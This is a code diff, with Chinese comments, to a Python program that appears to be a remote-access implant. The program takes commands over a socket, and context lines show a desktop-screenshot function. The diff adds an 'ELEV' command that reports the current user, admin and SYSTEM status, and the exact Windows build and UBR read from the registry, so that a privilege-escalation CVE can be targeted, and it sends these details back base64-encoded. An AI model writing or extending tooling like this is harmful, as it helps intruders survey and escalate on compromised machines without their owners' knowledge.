@@ -90,6 +90,39 @@ def _force_remove_tree(path):
     shutil.rmtree(path, onerror=onerror)
 
 
+def _elev_info():
+    """身份 / 管理员 / SYSTEM / 构建号+UBR：提权判定与日志都要这四项。
+
+    UBR 必须从注册表取 —— platform.version() 一般只有 10.0.19045，没有修订号，
+    缺它就无法和 CVE 的修复基线比较（19045.7724 受影响、19045.7725 已修复）。
+    """
+    admin = "0"
+    build = ubr = 0
+    if os.name == "nt":
+        try:
+            import ctypes
+            if ctypes.windll.shell32.IsUserAnAdmin():
+                admin = "1"
+        except Exception:
+            pass
+        try:
+            import winreg
+            with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
+                                r"SOFTWARE\Microsoft\Windows NT\CurrentVersion") as key:
+                build = int(winreg.QueryValueEx(key, "CurrentBuildNumber")[0])
+                ubr = int(winreg.QueryValueEx(key, "UBR")[0])
+        except Exception:
+            build = ubr = 0
+        if not build:
+            try:
+                build = sys.getwindowsversion().build
+            except Exception:
+                build = 0
+    low = (user or "").strip().lower()
+    is_system = "1" if (low == "system" or low.endswith("\\system")) else "0"
+    return [user or "?", admin, is_system, "%d.%d" % (build, ubr)]
+
+
 def _shot_png():
     """Windows 下用 GDI 抓**整个虚拟桌面**并存成 PNG（标准库 zlib + ctypes）。
 
@@ -278,6 +311,8 @@ def main():
         try:
             if cmd == "PING":
                 _send(sock, "PONG " + time.strftime("%Y-%m-%dT%H:%M:%S"))
+            elif cmd == "ELEV":
+                _send(sock, "ELEV " + _b64("|".join(_elev_info())))
             elif cmd == "INFO":
                 info = [user, sid, host, "%s %s" % (sys.platform, sys.version.split()[0])]
                 _send(sock, "INFO " + _b64("|".join(info)))
